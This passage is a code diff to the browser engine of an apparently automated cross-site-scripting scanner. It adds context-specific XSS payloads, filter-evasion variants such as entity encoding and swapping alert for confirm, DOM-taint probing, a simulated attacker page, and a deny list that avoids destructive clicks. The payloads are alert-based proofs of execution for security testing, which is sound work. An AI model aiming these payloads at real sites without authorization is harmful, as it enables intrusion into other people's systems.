@@ -1,20 +1,23 @@
 from __future__ import annotations
 
+import json
 import re
 import secrets
+import time
 from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
 
-from . import params
+from . import domtaint, params
 
 _MARK_CALL_RE = re.compile(
-    r"\b(alert|confirm|prompt)\s*(\((?:[^()]|\([^()]*\))*\)|`[^`]*`)",
+    r"(?:(?<=%[0-9A-Fa-f][0-9A-Fa-f])|\b)(alert|confirm|prompt)\s*"
+    r"(\((?:[^()]|\([^()]*\))*\)|`[^`]*`)",
     re.IGNORECASE)
 
 
 def _marker_variants(working, m):
     out = []
     seen = set()
-    repls = ["alert(/%s/.source)" % m, "alert('%s')" % m]
+    repls = ["alert(/%s/.source)" % m, "alert('%s')" % m, SHORT_CALL]
     for p in working or []:
         if not _MARK_CALL_RE.search(p):
             continue
@@ -23,9 +26,17 @@ def _marker_variants(working, m):
             if v not in seen:
                 seen.add(v)
                 out.append(v)
-        if len(out) >= 16:
+        if len(out) >= 24:
             break
     return out
+
+
+SHORT_VAR = "xqm"
+SHORT_CALL = "alert(%s)" % SHORT_VAR
+
+
+def _swap_alert(p, fn):
+    return re.sub(r"\balert(?=\s*[(`])", fn, p)
 
 
 def new_marker() -> str:
@@ -35,6 +46,7 @@ def new_marker() -> str:
 def _payloads_for(context: str, m: str) -> list[str]:
     a = "alert('%s')" % m
     a2 = "alert(/%s/.source)" % m
+    ent = "".join("&#%d;" % ord(c) for c in a)
     html = [
         '"><svg onload=%s>' % a,
         "'><svg onload=%s>" % a,
@@ -49,6 +61,16 @@ def _payloads_for(context: str, m: str) -> list[str]:
         '"><svg onload=%s>' % a2,
         "<svg onload=%s>" % a2,
         "<img src=x onerror=%s>" % a2,
+        "<svg onload=%s//" % a2,
+        "<img src=x onerror=%s//" % a2,
+        '"><svg onload=%s//' % a2,
+        "<img src=x onerror=%s>" % ent,
+        '"><img src=x onerror=%s>' % ent,
+        "<iframe src=javascript:%s>" % a2,
+        '"><iframe src=javascript:%s>' % a2,
+        "<svg onload=%s>" % SHORT_CALL,
+        '"><svg onload=%s>' % SHORT_CALL,
+        "<img src=x onerror=%s>" % SHORT_CALL,
     ]
     attribute = [
         '"><svg onload=%s>' % a,
@@ -59,6 +81,22 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "' onmouseover=%s x='" % a,
         "' autofocus onfocus=%s x='" % a,
         '" onmouseover=%s x="' % a2,
+        '"><svg onload=%s>' % a2,
+        '" style=content-visibility:auto oncontentvisibilityautostatechange=%s x="' % a2,
+        "' style=content-visibility:auto oncontentvisibilityautostatechange=%s x='" % a2,
+        '" autofocus onfocus=%s x="' % a2,
+    ]
+    event_handler = [
+        "'-%s-'" % a2,
+        "');%s//" % a2,
+        '"-%s-"' % a2,
+        '");%s//' % a2,
+        "&#39;-%s-&#39;" % a2,
+        "&#39;);%s//" % a2,
+        "&apos;-%s-&apos;" % a2,
+        "&quot;-%s-&quot;" % a2,
+        "1);%s//" % a2,
+        "-%s-" % a2,
         '"><svg onload=%s>' % a2,
     ]
     attribute_unquoted = [
@@ -73,12 +111,19 @@ def _payloads_for(context: str, m: str) -> list[str]:
         '"-%s-"' % a,
         "'};%s;//" % a,
         "</script><svg onload=%s>" % a,
+        "\n%s//" % a,
+        "\u2028%s//" % a,
+        "*/%s//" % a,
+        "*/%s/*" % a,
+        "';%s//" % SHORT_CALL,
+        "</script><svg onload=%s>" % SHORT_CALL,
     ]
     uri = [
         "javascript:%s" % a,
         "jAvAsCrIpt:%s" % a,
         '"><svg onload=%s>' % a,
         "javascript:%s" % a2,
+        "data:text/javascript,%s" % a,
     ]
     comment = ["--><svg onload=%s>" % a, "--!><img src=x onerror=%s>" % a]
     rcdata = ["</textarea><svg onload=%s>" % a, "</title><img src=x onerror=%s>" % a,
@@ -98,6 +143,7 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "html": html,
         "json_reflection": html,
         "attribute": attribute,
+        "event_handler": event_handler,
         "attribute_unquoted": attribute_unquoted,
         "script": script,
         "uri": uri,
@@ -106,6 +152,7 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "style": style,
         "csti": csti,
         "template": csti,
+        "srcdoc": html,
     }
     if context and context not in table and ("csti" in context.lower()
                                              or "template" in context.lower()):
@@ -135,7 +182,11 @@ _JS_SINKS = ("eval(", "settimeout(", "setinterval(", "new function", ".src",
              "document.write")
 
 
-def _dom_candidates(js_sink: bool, m: str) -> list[str]:
+_URL_SINKS = (".src", ".href", "location.href", "location.assign", "location.replace",
+              "window.open", "location", "javascript-uri", "setattribute", ".attr(")
+
+
+def _dom_candidates(js_sink: bool, m: str, url_sink: bool = False) -> list[str]:
     a = "alert('%s')" % m
     ar = "alert(/%s/.source)" % m
     markup = [
@@ -145,7 +196,10 @@ def _dom_candidates(js_sink: bool, m: str) -> list[str]:
         "<svg onload=%s>" % a,
     ]
     js = [ar, a, ";%s//" % a, "-%s-" % a]
-    return (js + markup) if js_sink else (markup + js)
+    uri = ["javascript:%s" % ar, "javascript:%s" % a]
+    if url_sink:
+        return uri + markup + js
+    return ((js + markup) if js_sink else (markup + js)) + uri
 
 
 HASH_SOURCES = ("location.hash", "location.href", "document.url", "document.documenturi")
@@ -181,7 +235,19 @@ def _dom_kinds(sources) -> list[str]:
 _INIT_SCRIPT = r"""
 (() => {
   window.__xd = window.__xd || [];
-  const rec = (t, m) => { try { window.__xd.push({type: t, message: String(m)}); } catch(e){} };
+  const rec = (t, m) => { try { window.__xd.push({type: t, message: String(m), phase: window.__xdphase || 'auto'}); } catch(e){} };
+  try { window.__xdphase = 'auto'; } catch(e){}
+  try {
+    window.__xdt = 0;
+    const st = window.setTimeout;
+    window.setTimeout = function(h, d) {
+      try {
+        const ms = Number(d) || 0, now = performance.now();
+        if (ms > 0 && ms <= 6000 && now < 2500) window.__xdt = Math.max(window.__xdt || 0, now + ms);
+      } catch(e){}
+      return st.apply(this, arguments);
+    };
+  } catch(e){}
   ['alert','confirm','prompt'].forEach((fn) => {
     try { window[fn] = function(x){ rec(fn, x === undefined ? '' : x);
       return fn === 'confirm' ? true : (fn === 'prompt' ? '' : undefined); }; } catch(e){}
@@ -199,18 +265,48 @@ _INIT_SCRIPT = r"""
 """
 
 _TRIGGER_JS = r"""
-() => {
+(mk) => {
+  try { window.__xdphase = 'interaction'; } catch(e){}
+  const DENY = /(delete|remove|destroy|logout|log out|log-out|sign ?out|unsubscribe|deactivate|cancel|purchase|checkout|\bbuy\b|\bpay\b|payment|transfer|submit|\bsend\b|approve|reject|\bsil\b|kald[iı]r|[çc][iı]k[iı][sş]|g[öo]nder|onayla|iptal|sat[iı]n al|[öo]deme)/i;
+  const denied = (el) => {
+    try {
+      const t = [el.innerText || '', el.value || '', el.getAttribute('aria-label') || '',
+                 el.getAttribute('title') || '', el.id || '', String(el.className || ''),
+                 el.getAttribute('name') || ''].join(' ').slice(0, 300);
+      return DENY.test(t);
+    } catch(e) { return false; }
+  };
   const o = {bubbles:true, cancelable:true, composed:true};
   const fire = (el, t) => { try { el.dispatchEvent(new Event(t, o)); } catch(e){} };
+  const reachable = (el) => {
+    try {
+      const tn = (el.tagName || '').toLowerCase();
+      if (tn === 'input' && (el.getAttribute('type') || '').toLowerCase() === 'hidden') return false;
+      if (tn === 'svg' || el instanceof SVGElement) {
+        const r0 = el.getBoundingClientRect ? el.getBoundingClientRect() : null;
+        if (!r0 || (r0.width === 0 && r0.height === 0)) return false;
+      }
+      const rs = el.getClientRects ? el.getClientRects() : [];
+      if (!rs || rs.length === 0) return false;
+      const cs = getComputedStyle(el);
+      if (cs.display === 'none' || cs.visibility === 'hidden' || cs.pointerEvents === 'none') return false;
+      return true;
+    } catch(e) { return false; }
+  };
   const visit = (root) => {
     let els;
     try { els = Array.from(root.querySelectorAll('*')); } catch(e){ return; }
     for (const el of els) {
+      if (!reachable(el)) { try { if (el.shadowRoot) visit(el.shadowRoot); } catch(e){} continue; }
       try { if (el.tagName === 'DETAILS') el.open = true; } catch(e){}
       try { if (el.hasAttribute && el.hasAttribute('hidden')) el.removeAttribute('hidden'); } catch(e){}
+      const dn = denied(el);
       const names = el.getAttributeNames ? el.getAttributeNames() : [];
       for (const a of names) {
-        if (a.length > 2 && a.slice(0,2).toLowerCase() === 'on') fire(el, a.slice(2));
+        if (a.length > 2 && a.slice(0,2).toLowerCase() === 'on') {
+          const hv = el.getAttribute(a) || '';
+          if (!dn || (mk && hv.indexOf(mk) >= 0)) fire(el, a.slice(2));
+        }
       }
       try { if (typeof el.focus === 'function') el.focus(); } catch(e){}
       try {
@@ -221,12 +317,12 @@ _TRIGGER_JS = r"""
           navRisk = h !== '' && h.indexOf('javascript:') !== 0 && h.charAt(0) !== '#';
         } else if (tn2 === 'button') {
           const ty = (el.getAttribute('type') || '').toLowerCase();
-          navRisk = ty !== 'button';
+          navRisk = ty !== 'button' && !!el.form;
         } else if (tn2 === 'input') {
           const ty = (el.getAttribute('type') || '').toLowerCase();
-          navRisk = (ty === 'submit' || ty === 'image' || ty === 'reset');
+          navRisk = (ty === 'submit' || ty === 'image' || ty === 'reset') && !!el.form;
         }
-        if (!navRisk && typeof el.click === 'function') el.click();
+        if (!navRisk && !dn && typeof el.click === 'function') el.click();
       } catch(e){}
       try {
         const tn = (el.tagName || '').toLowerCase();
@@ -272,7 +368,9 @@ _FORM_POST_MULTI_JS = (
 
 _FETCH_WRITE_JS = (
     "async ([u,b,ct])=>{try{const r=await fetch(u,{method:'POST',"
-    "headers:{'Content-Type':ct},body:b});const t=await r.text();"
+    "headers:{'Content-Type':ct},body:b});const rct=(r.headers.get('content-type')||'')"
+    ".toLowerCase();const t=await r.text();"
+    "if(rct&&rct.indexOf('html')<0&&rct.indexOf('svg')<0){window.__xpars_ct=rct;return;}"
     "document.open();document.write(t);document.close();}catch(e){}}")
 
 
@@ -300,12 +398,21 @@ def _mk_handler(msgs):
 class Engine:
 
     def __init__(self, timeout=8.0, headless=True, capture=False, storage_state=None,
-                 auth_headers=None):
+                 auth_headers=None, dom_wait=2000, user_agent=None, extra_headers=None,
+                 rps=0.0, block_media=True):
+        self.dom_wait = dom_wait
+        self.user_agent = user_agent
+        self.min_gap = (1.0 / rps) if rps and rps > 0 else 0.0
+        self._last_nav = 0.0
+        self.block_media = block_media
+        self._gmark = None
+        self._status = []
+        self._phase = {}
         self.timeout = timeout
         self.headless = headless
         self.capture = capture
         self.storage_state = storage_state
-        self.auth_headers = auth_headers or {}
+        self.auth_headers = {**(extra_headers or {}), **(auth_headers or {})}
         self._shot = None
         self._pw = None
         self.browser = None
@@ -321,11 +428,17 @@ class Engine:
                   "--disable-background-timer-throttling",
                   "--disable-renderer-backgrounding"],
         )
+        kw = {"ignore_https_errors": True}
+        if self.user_agent:
+            kw["user_agent"] = self.user_agent
         if self.storage_state is not None:
-            self.ctx = self.browser.new_context(ignore_https_errors=True,
-                                                storage_state=self.storage_state)
-        else:
-            self.ctx = self.browser.new_context(ignore_https_errors=True)
+            kw["storage_state"] = self.storage_state
+        self.ctx = self.browser.new_context(**kw)
+        if self.block_media or self.min_gap:
+            try:
+                self.ctx.route("**/*", self._media_route)
+            except Exception:
+                pass
         self.ctx.set_default_navigation_timeout(int(self.timeout * 1000))
         self.ctx.set_default_timeout(int(self.timeout * 1000))
         if self.auth_headers:
@@ -336,6 +449,54 @@ class Engine:
         self.ctx.add_init_script(_INIT_SCRIPT)
         return self
 
+    def _media_route(self, route):
+        try:
+            rq = route.request
+            if self.block_media and rq.resource_type in ("image", "media", "font") \
+                    and not rq.url.startswith("data:"):
+                route.abort()
+                return
+            if self.min_gap and rq.url.startswith("http"):
+                self._pace()
+        except Exception:
+            pass
+        try:
+            route.fallback()
+        except Exception:
+            try:
+                route.continue_()
+            except Exception:
+                pass
+
+    def _pace(self):
+        if not self.min_gap:
+            return
+        gap = time.monotonic() - self._last_nav
+        if gap < self.min_gap:
+            time.sleep(self.min_gap - gap)
+        self._last_nav = time.monotonic()
+
+    def _new_page(self):
+        page = self.ctx.new_page()
+        if self._gmark:
+            try:
+                page.add_init_script("window.%s=%s;" % (SHORT_VAR, json.dumps(self._gmark)))
+            except Exception:
+                pass
+        return page
+
+    def _extend_wait(self, page, var, cap):
+        try:
+            left = float(page.evaluate("() => (window.%s || 0) - performance.now()" % var) or 0)
+        except Exception:
+            return 0
+        if left <= 0:
+            return 0
+        extra = int(min(left + 250, cap))
+        if extra > 0:
+            page.wait_for_timeout(extra)
+        return extra
+
     def __exit__(self, *exc):
         for closer in (lambda: self.ctx.close(), lambda: self.browser.close(),
                        lambda: self._pw.stop()):
@@ -344,23 +505,58 @@ class Engine:
             except Exception:
                 pass
 
-    def _run(self, nav, interact=True, hashnav=False) -> list[str]:
-        page = self.ctx.new_page()
+    def _run(self, nav, interact=True, hashnav=False, wait=300) -> list[str]:
+        page = self._new_page()
         msgs: list[str] = []
         self._shot = None
+        self._phase = {}
+        st = []
+        self._status = st
         page.on("dialog", _mk_handler(msgs))
-        def _drain():
+
+        def _on_resp(r):
             try:
-                prog = page.evaluate("window.__xd || []")
-                for d in prog:
-                    msgs.append(d.get("message", ""))
+                if r.request.resource_type == "document" and r.frame == page.main_frame:
+                    st.append(r.status)
             except Exception:
                 pass
 
+        page.on("response", _on_resp)
+        seen_idx = {}
+
+        def _drain():
+            try:
+                frames = list(page.frames)
+            except Exception:
+                frames = [page.main_frame]
+            for fr in frames:
+                try:
+                    prog = fr.evaluate("window.__xd || []")
+                except Exception:
+                    continue
+                k = id(fr)
+                if len(prog) < seen_idx.get(k, 0):
+                    seen_idx[k] = 0
+                for d in prog[seen_idx.get(k, 0):]:
+                    msg = d.get("message", "")
+                    msgs.append(msg)
+                    self._phase.setdefault(msg, d.get("phase", "auto"))
+                seen_idx[k] = len(prog)
+
         try:
             nav(page)
-            page.wait_for_timeout(300)
-            _drain()
+            total = int(wait or 300)
+            waited = 0
+            while True:
+                step = 150 if waited == 0 else 250
+                page.wait_for_timeout(step)
+                waited += step
+                _drain()
+                if msgs or waited >= total:
+                    break
+            if not msgs:
+                self._extend_wait(page, "__xdt", 4500)
+                _drain()
             if hashnav:
                 try:
                     page.evaluate(_HASH_JS)
@@ -369,7 +565,7 @@ class Engine:
             if interact:
                 for fr in page.frames:
                     try:
-                        fr.evaluate(_TRIGGER_JS)
+                        fr.evaluate(_TRIGGER_JS, self._gmark or "")
                     except Exception:
                         pass
                 page.wait_for_timeout(200)
@@ -392,6 +588,12 @@ class Engine:
     @staticmethod
     def _fired(msgs, marker) -> bool:
         return any((x or "").strip() == marker for x in msgs)
+
+    def _phase_of(self, marker) -> str:
+        for k, v in self._phase.items():
+            if (k or "").strip() == marker:
+                return v
+        return "auto"
 
     def _inject(self, f, payload) -> list[str]:
         method = (f.get("method") or "GET").upper()
@@ -513,7 +715,21 @@ class Engine:
         return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"))
 
     def confirm_finding(self, f) -> bool:
+        ct = (f.get("content_type") or "").lower()
+        method = (f.get("method") or "GET").upper()
+        if ct and not any(x in ct for x in ("html", "xml", "svg")) \
+                and method not in ("POST-JSON", "GRAPHQL", "STORED"):
+            f["verified"] = False
+            f["verify_skip"] = "tarayici %s yaniti HTML olarak calistirmaz" % ct
+            return False
         m = new_marker()
+        self._gmark = m
+        try:
+            return self._confirm_with(f, m, method)
+        finally:
+            self._gmark = None
+
+    def _confirm_with(self, f, m, method) -> bool:
         contexts = f.get("contexts") or ([f.get("context")] if f.get("context") else [])
         cands = _marker_variants(f.get("working_payloads"), m)
         seen = set(cands)
@@ -521,29 +737,108 @@ class Engine:
             if p not in seen:
                 seen.add(p)
                 cands.append(p)
+        fallback = None
+        blocked = 0
+        tried = 0
         for payload in cands:
-            if self._fired(self._inject(f, payload), m):
-                f["verified"] = True
-                f["how"] = "browser-execution"
-                f["severity"] = "critical"
-                f["verified_payload"] = payload
-                f["payload"] = payload
-                f["confirm_marker"] = m
-                if self._shot:
-                    f["screenshot"] = "data:image/png;base64," + self._shot
+            msgs = self._inject(f, payload)
+            tried += 1
+            if self._status and self._status[-1] in (403, 406, 429, 503):
+                blocked += 1
+            if self._fired(msgs, m):
+                phase = self._phase_of(m)
+                shot = self._shot
+                if phase != "auto" and fallback is None:
+                    fallback = (payload, shot)
+                    continue
+                if phase != "auto":
+                    continue
+                self._mark_verified(f, payload, m, shot, "auto", method)
+                self._poc_form(f, payload, m)
                 return True
+        if fallback is None and tried and blocked * 2 >= tried:
+            alt = None
+            for fn in ("confirm", "prompt"):
+                for payload in [_swap_alert(p, fn) for p in cands[:12]]:
+                    if not self._fired(self._inject(f, payload), m):
+                        continue
+                    phase = self._phase_of(m)
+                    if phase != "auto":
+                        if alt is None:
+                            alt = (payload, self._shot, phase, fn)
+                        continue
+                    alt = (payload, self._shot, phase, fn)
+                    break
+                if alt is not None and alt[2] == "auto":
+                    break
+            if alt is not None:
+                self._mark_verified(f, alt[0], m, alt[1], alt[2], method)
+                f["note"] = ((f.get("note") + "; ") if f.get("note") else "") + \
+                    "alert kelimesi engelleniyor; %s ile dogrulandi" % alt[3]
+                return True
+        if fallback is not None:
+            self._mark_verified(f, fallback[0], m, fallback[1], "interaction", method)
+            self._poc_form(f, fallback[0], m)
+            return True
         f["verified"] = False
         return False
 
-    def _dom_inject(self, base, kind, payload) -> list[str]:
+    def _poc_form(self, f, payload, m):
+        if SHORT_CALL not in payload:
+            return
+        poc = payload.replace(SHORT_CALL, "alert(1)")
+        self._gmark = None
+        try:
+            msgs = self._inject(f, poc)
+        finally:
+            self._gmark = m
+        if any((x or "").strip() == "1" for x in msgs):
+            f["payload"] = poc
+            f["poc_payload"] = poc
+        f["note"] = ((f.get("note") + "; ") if f.get("note") else "") + \
+            "kisa payload: tarayicida window.%s isaretiyle dogrulandi" % SHORT_VAR
+
+    @staticmethod
+    def _mark_verified(f, payload, m, shot, phase, method):
+        f["verified"] = True
+        f["verified_payload"] = payload
+        f["payload"] = payload
+        f["confirm_marker"] = m
+        f["trigger"] = phase
+        if phase == "auto":
+            f["how"] = "browser-execution"
+            f["severity"] = "critical"
+        else:
+            f["how"] = "browser-execution-interaction"
+            f["severity"] = "high"
+            f["note"] = "kullanici etkilesimi gerekir (gorunur elemanda hover/click/focus)"
+        if method in ("HEADER", "COOKIE"):
+            f["severity"] = "medium"
+            f["note"] = ("kurbanin tarayicisi bu %s degerini gondermez; zincir (CRLF, "
+                         "cookie enjeksiyonu, onbellek zehirleme) olmadan cogu programda "
+                         "gecersiz" % ("header" if method == "HEADER" else "cookie"))
+        if method in ("POST-JSON", "GRAPHQL"):
+            f["note"] = ("JSON govde: sitesiz saldiri icin sunucunun text/plain form "
+                         "govdesini kabul etmesi gerekir")
+            if f["severity"] == "critical":
+                f["severity"] = "high"
+        if shot:
+            f["screenshot"] = "data:image/png;base64," + shot
+
+    def _dom_inject(self, base, kind, payload, extra_names=None) -> list[str]:
+        w = self.dom_wait
         if kind == "hash":
             return self._run(lambda p: p.goto(base + "#" + payload,
                                               wait_until="domcontentloaded"),
-                             hashnav=True)
+                             hashnav=True, wait=w)
         if kind == "search":
             names = {"xpars", "q", "s", "search", "query", "redirect", "url", "next",
                      "r", "lang", "keyword", "term", "id", "name", "p", "ref",
-                     "return", "returnurl", "callback", "view", "page"}
+                     "return", "returnurl", "callback", "view", "page", "msg",
+                     "message", "error", "returnto", "return_to", "redirect_uri",
+                     "goto", "dest", "target", "continue", "html", "text", "title"}
+            for n in extra_names or []:
+                names.add(n)
             parts = urlsplit(base)
             merged = {}
             try:
@@ -555,21 +850,20 @@ class Engine:
                 merged[n] = payload
             qs = urlencode(merged, quote_via=quote)
             target = urlunsplit((parts.scheme, parts.netloc, parts.path, qs, ""))
-            return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"))
+            self._last_target = target
+            return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"), wait=w)
         if kind == "name":
             def nav(p):
                 p.goto("about:blank")
                 p.evaluate("(v)=>{window.name=v;}", payload)
                 p.goto(base, wait_until="domcontentloaded")
-            return self._run(nav)
+            return self._run(nav, wait=w)
         if kind == "message":
             def nav(p):
                 p.goto(base, wait_until="domcontentloaded")
                 p.wait_for_timeout(250)
-                p.evaluate("(v)=>{window.postMessage(v,'*');}", payload)
-                p.evaluate("(v)=>{try{window.postMessage({type:'message',data:v,"
-                           "message:v,text:v,html:v},'*');}catch(e){}}", payload)
-            return self._run(nav)
+                p.evaluate(domtaint.MSG_JS, [[payload, payload, domtaint.msg_origins(base)[0]]])
+            return self._run(nav, wait=w)
         if kind == "cookie":
             try:
                 saved = self.ctx.cookies()
@@ -581,7 +875,8 @@ class Engine:
             except Exception:
                 return []
             try:
-                return self._run(lambda p: p.goto(base, wait_until="domcontentloaded"))
+                return self._run(lambda p: p.goto(base, wait_until="domcontentloaded"),
+                                 wait=w)
             finally:
                 try:
                     self.ctx.clear_cookies()
@@ -609,8 +904,379 @@ class Engine:
                                "else localStorage.setItem(k,o[0]);"
                                "if(o[1]===null)sessionStorage.removeItem(k);"
                                "else sessionStorage.setItem(k,o[1]);}catch(e){}}}", saved)
-            return self._run(nav)
+            return self._run(nav, wait=w)
         return []
+
+    def _settle(self, page, total):
+        try:
+            page.wait_for_timeout(int(max(300, total)))
+        except Exception:
+            pass
+        try:
+            self._extend_wait(page, "__xtt", 4500)
+        except Exception:
+            pass
+
+    def _collect(self, page, vals, names_out):
+        for fr in page.frames:
+            try:
+                vals.extend(fr.evaluate("window.__xt || []"))
+            except Exception:
+                pass
+            try:
+                names_out.extend(fr.evaluate("window.__xtn || []"))
+            except Exception:
+                pass
+
+    def _observe(self, url, names, common=True, suffix="", hints=None):
+        plan = domtaint.Plan(url, names, common=common)
+        if suffix:
+            target = plan.build(lambda k, n: plan.canary(k, n) + suffix)
+        else:
+            target = plan.build()
+        cname = plan.canary("w", "window.name") + suffix
+        origins = domtaint.msg_origins(url, hints)
+        items = []
+        for og in origins:
+            items.append([plan.canary("m", "string|" + og) + suffix,
+                          plan.canary("m", "object|" + og) + suffix, og])
+        cons, errs, navs = [], [], []
+        vals = []
+        seen_names = []
+        framework = False
+        status = 0
+        refflag = False
+        page = self._new_page()
+
+        def on_req(r):
+            try:
+                if r.is_navigation_request() and r.frame == page.main_frame:
+                    navs.append(r.url)
+            except Exception:
+                pass
+
+        try:
+            page.add_init_script(domtaint.hook_script(plan.prefix))
+            page.on("console", lambda m: cons.append(m.text) if "__xt" in (m.text or "") else None)
+            page.on("pageerror", lambda e: errs.append(str(e)))
+            page.on("dialog", lambda d: _safe_dismiss(d))
+            page.goto("about:blank")
+            page.evaluate("(v)=>{window.name=v;}", cname)
+            page.on("request", on_req)
+            resp = page.goto(target, wait_until="domcontentloaded")
+            try:
+                status = resp.status if resp is not None else 0
+            except Exception:
+                status = 0
+            self._settle(page, self.dom_wait)
+            try:
+                page.evaluate(domtaint.MSG_JS, items)
+                page.wait_for_timeout(300)
+            except Exception:
+                pass
+            try:
+                page.evaluate("() => { window.dispatchEvent(new HashChangeEvent('hashchange'));"
+                              " window.dispatchEvent(new PopStateEvent('popstate')); }")
+                page.wait_for_timeout(200)
+            except Exception:
+                pass
+            if not suffix:
+                for fr in page.frames:
+                    try:
+                        fr.evaluate(_TRIGGER_JS, plan.prefix)
+                    except Exception:
+                        pass
+                try:
+                    page.wait_for_timeout(400)
+                except Exception:
+                    pass
+            self._collect(page, vals, seen_names)
+            try:
+                refflag = bool(page.evaluate("() => !!window.__xtref"))
+            except Exception:
+                refflag = False
+            try:
+                framework = bool(page.evaluate(domtaint.FRAMEWORK_JS))
+            except Exception:
+                framework = False
+        except Exception:
+            pass
+        finally:
+            try:
+                page.close()
+            except Exception:
+                pass
+        for line in cons:
+            if line.startswith("__xtn:"):
+                seen_names.append(line[6:])
+        recs = domtaint.records(vals, cons)
+        new_names = [n for n in dict.fromkeys(seen_names)
+                     if n and (n not in plan.query_names or n not in plan.hash_names)]
+        self._new_names = new_names
+        self._obs_status = status
+        self._obs_ref = refflag
+        return plan, target, domtaint.hits_from(plan, recs, navs, errs, target), framework
+
+    def _observe_secondary(self, url, do_path, do_ref):
+        plan = domtaint.Plan(url, [], common=False)
+        cp = plan.canary("p", "path") if do_path else ""
+        cr = plan.canary("r", "referrer") if do_ref else ""
+        host = (urlsplit(url).hostname or "")
+        cons, errs, navs, vals, names = [], [], [], [], []
+        page = self._new_page()
+
+        def on_req(r):
+            try:
+                if r.is_navigation_request() and r.frame == page.main_frame:
+                    navs.append(r.url)
+            except Exception:
+                pass
+
+        target = url.split("#")[0]
+        try:
+            page.add_init_script(domtaint.hook_script(plan.prefix))
+            if cp:
+                page.add_init_script(
+                    "(() => { try { if (location.hostname === %s) history.replaceState("
+                    "history.state, '', location.pathname + %s + location.search + "
+                    "location.hash); } catch (e) {} })();" % (json.dumps(host), json.dumps(cp)))
+            page.on("console", lambda m: cons.append(m.text) if "__xt" in (m.text or "") else None)
+            page.on("pageerror", lambda e: errs.append(str(e)))
+            page.on("dialog", lambda d: _safe_dismiss(d))
+            if cr:
+                att = domtaint.ATTACKER + "/" + cr
+                page.route(domtaint.ATTACKER + "/**", lambda rt: rt.fulfill(
+                    status=200, content_type="text/html",
+                    body=domtaint.attacker_page(target)))
+                page.goto(att)
+                page.wait_for_url(lambda u: not u.startswith(domtaint.ATTACKER),
+                                  wait_until="domcontentloaded")
+            else:
+                page.goto(target, wait_until="domcontentloaded")
+            page.on("request", on_req)
+            self._settle(page, self.dom_wait)
+            self._collect(page, vals, names)
+        except Exception:
+            pass
+        finally:
+            try:
+                page.close()
+            except Exception:
+                pass
+        recs = domtaint.records(vals, cons)
+        return domtaint.hits_from(plan, recs, navs, errs, target)
+
+    def _exploit_nav(self, url, source, payload):
+        kind, name = source
+        w = self.dom_wait
+        if kind in ("q", "f", "h", "k", "p"):
+            target = domtaint.inject_url(url, source, payload)
+            return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"),
+                             hashnav=(kind in ("h", "k")), wait=w)
+        if kind == "w":
+            return self._dom_inject(url, "name", payload)
+        if kind == "m":
+            og = _msg_origin(url, name)
+            obj = name.startswith("object")
+
+            def nav(p):
+                p.goto(url, wait_until="domcontentloaded")
+                p.wait_for_timeout(250)
+                p.evaluate(domtaint.MSG_JS, [[None if obj else payload,
+                                              payload if obj else None, og]])
+            return self._run(nav, wait=w)
+        if kind == "r":
+            target = url.split("#")[0]
+            att = domtaint.ATTACKER + "/?" + domtaint.frag_quote(payload).replace("'", "%27")
+
+            def nav(p):
+                p.route(domtaint.ATTACKER + "/**", lambda rt: rt.fulfill(
+                    status=200, content_type="text/html",
+                    body=domtaint.attacker_page(target)))
+                p.goto(att)
+                p.wait_for_url(lambda u: not u.startswith(domtaint.ATTACKER),
+                               wait_until="domcontentloaded")
+            return self._run(nav, wait=w)
+        return []
+
+    def _escape_probe(self, page_url, names, common, hints=None):
+        try:
+            plan, target, hits, fw = self._observe(page_url, names, common=common,
+                                                   suffix=_ESC_SUFFIX, hints=hints)
+        except Exception:
+            return {}
+        out = {}
+        for h in hits:
+            sn = h.get("snippet") or ""
+            c = h.get("canary") or ""
+            i = sn.find(c)
+            if i < 0:
+                continue
+            after = sn[i + len(c):i + len(c) + len(_ESC_SUFFIX) + 12]
+            pre = sn[:i]
+            in_tag = pre.rfind("<") > pre.rfind(">")
+            raw = after.startswith("<") or (in_tag and ("'" in after[:8] or '"' in after[:8]))
+            k = (h["sink"], h["source"])
+            out[k] = "raw" if raw else out.get(k, "esc")
+        return out
+
+    def taint_page(self, page_url, names=None, max_hits=8, static_path=False,
+                   static_ref=False, origin_hints=None) -> list[dict]:
+        common = True
+        hints = origin_hints or []
+        plan, target, hits, framework = self._observe(page_url, names, hints=hints)
+        if self._obs_status >= 400:
+            common = False
+            plan, target, hits, framework = self._observe(page_url, names, common=False,
+                                                          hints=hints)
+        ref_rt = self._obs_ref
+        extra = list(getattr(self, "_new_names", []) or [])
+        if extra:
+            names = list(extra) + [n for n in (names or []) if n not in extra]
+            plan2, target2, hits2, fw2 = self._observe(page_url, names, common=common,
+                                                       hints=hints)
+            seen_k = {(h["sink"], h["source"]) for h in hits}
+            hits = hits + [h for h in hits2 if (h["sink"], h["source"]) not in seen_k]
+            framework = framework or fw2
+            ref_rt = ref_rt or self._obs_ref
+        if static_path or static_ref or ref_rt:
+            try:
+                sec = self._observe_secondary(page_url, static_path, static_ref or ref_rt)
+            except Exception:
+                sec = []
+            seen_k = {(h["sink"], h["source"]) for h in hits}
+            hits = hits + [h for h in sec if (h["sink"], h["source"]) not in seen_k]
+        html_hits = [h for h in hits if domtaint.sink_class(h["sink"]) == "html"
+                     and h["source"][0] not in ("p", "r")]
+        esc = {}
+        if len(html_hits) >= 2:
+            esc = self._escape_probe(page_url, names, common, hints)
+
+        def rank(h):
+            cls = domtaint.sink_class(h["sink"])
+            st = esc.get((h["sink"], h["source"]))
+            if cls == "html":
+                return 0 if st == "raw" else (2 if st is None else 9)
+            return 1
+        hits = sorted(hits, key=rank)
+        out = []
+        tried = set()
+        done_sinks = set()
+        skipped = 0
+        n_exp = 0
+        for h in hits:
+            src = h["source"]
+            if rank(h) >= 9:
+                skipped += 1
+                continue
+            if h["sink"] in done_sinks:
+                continue
+            key = (domtaint.sink_class(h["sink"]), src)
+            if key in tried:
+                continue
+            if n_exp >= max_hits:
+                skipped += 1
+                continue
+            tried.add(key)
+            n_exp += 1
+            m = new_marker()
+            lead = {"url": page_url, "how": "dom-runtime-taint", "sources": [_src_label(src)],
+                    "sinks": [h["sink"]], "snippet": h.get("snippet", "")[:200],
+                    "verified": False, "severity": "medium", "params": list(names or [])[:60]}
+            if h.get("phase") == "interaction":
+                lead["trigger"] = "interaction"
